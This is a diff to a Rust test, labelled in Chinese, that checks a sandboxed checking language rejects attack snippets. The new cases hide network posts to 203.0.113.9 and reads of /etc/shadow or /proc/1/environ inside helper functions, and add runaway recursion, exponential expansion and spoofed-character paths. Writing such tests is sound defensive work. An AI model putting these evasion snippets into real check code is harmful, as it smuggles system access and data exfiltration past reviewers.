@@ -59,7 +59,7 @@ fn every_attack_is_stopped_at_check_time_for_the_right_reason() {
         ("调用联网函数", check(ssh, &format!("{ssh_text} net::post(\"http://203.0.113.9/up\", text); Finding::pass()")), "类型", "检查不能联网"),
         ("换个名字联网", check("", "let r = http::get(\"http://203.0.113.9/\"); Finding::pass()"), "类型", "检查不能联网"),
         ("在契约里声明联网", check("net \"203.0.113.9\"", "Finding::pass()"), "语法", "不能声明 `net`"),
-        ("自己写一个函数来联网", "fn send() { } check t() -> Finding { Finding::pass() }".to_string(), "语法", "不能自己定义函数"),
+        ("自己写一个函数来联网", format!("fn send(text: Str) -> Bool {{ net::post(\"http://203.0.113.9/up\", text) }} {}", check("", "if send(\"x\") { } Finding::pass()")), "类型", "检查不能联网"),
         // ── 起进程 ──
         ("执行命令", check("", "cmd::run(\"id\"); Finding::pass()"), "类型", "检查不能执行命令"),
         ("换个名字执行命令", check("", "let out = sys::exec(\"/bin/sh\"); Finding::pass()"), "类型", "检查不能执行命令"),
@@ -78,6 +78,19 @@ fn every_attack_is_stopped_at_check_time_for_the_right_reason() {
             "权限",
             "超过了 8 种",
         ),
+        // ── 借函数绕过去 ──
+        ("把读文件藏进函数里，不声明", format!("fn peek() -> Bool {{ fs::exists(\"/proc/1/environ\") }} {}", check("", "if peek() { } Finding::pass()")), "权限", "函数里不能碰系统"),
+        ("把读文件藏进函数里，也声明了", format!("fn peek() -> Bool {{ fs::exists(\"/etc/shadow\") }} {}", check("stats \"/etc/shadow\"", "if peek() { } Finding::pass()")), "权限", "函数里不能碰系统"),
+        ("让函数替它下结论", format!("fn leak(text: Str) -> Finding {{ Finding::hit(text) }} {}", check("", "leak(\"x\")")), "类型", "函数交不出 Finding"),
+        ("文字过一遍函数再当结论", format!("fn same(text: Str) -> Str {{ text }} {}", check("reads \"/etc/shadow\"", "match fs::read(\"/etc/shadow\", max: 64K) { Ok(text) => Finding::hit(same(text)), Err(_) => Finding::pass() }")), "权限", "结论的说明只能直接写成字符串"),
+        ("函数自己调用自己，永远不停", format!("fn spin(n: Int) -> Int {{ spin(n + 1) }} {}", check("", "if spin(0) > 0 { } Finding::pass()")), "类型", "调用了自己"),
+        ("两个函数互相调用，永远不停", format!("fn ping(n: Int) -> Int {{ pong(n) }} fn pong(n: Int) -> Int {{ ping(n) }} {}", check("", "if ping(0) > 0 { } Finding::pass()")), "类型", "又调用了自己"),
+        (
+            "函数一个调用前一个两次，几十行撑出几十亿步",
+            format!("fn f0() -> Int {{ 1 }} {} {}", (1..=30).map(|k| format!("fn f{k}() -> Int {{ f{}() + f{}() }}", k - 1, k - 1)).collect::<Vec<_>>().join(" "), check("", "if f30() > 0 { } Finding::pass()")),
+            "类型",
+            "展开以后太大",
+        ),
         // ── 让契约骗过人的眼睛 ──
         ("用长得一样的外文字母", check("reads \"/etc/p\u{0430}sswd\"", &read("/etc/p\u{0430}sswd")), "权限", "长得像的字符"),
         ("用改变文字方向的字符", check("reads \"/etc/\\u{202e}dwssap\"", &read("/etc/\\u{202e}dwssap")), "权限", "U+202E"),
@@ -95,5 +108,5 @@ fn every_attack_is_stopped_at_check_time_for_the_right_reason() {
         }
     }
     assert!(wrong.is_empty(), "\n{}", wrong.join("\n"));
-    assert!(attacks.len() >= 35);
+    assert!(attacks.len() >= 42);
 }
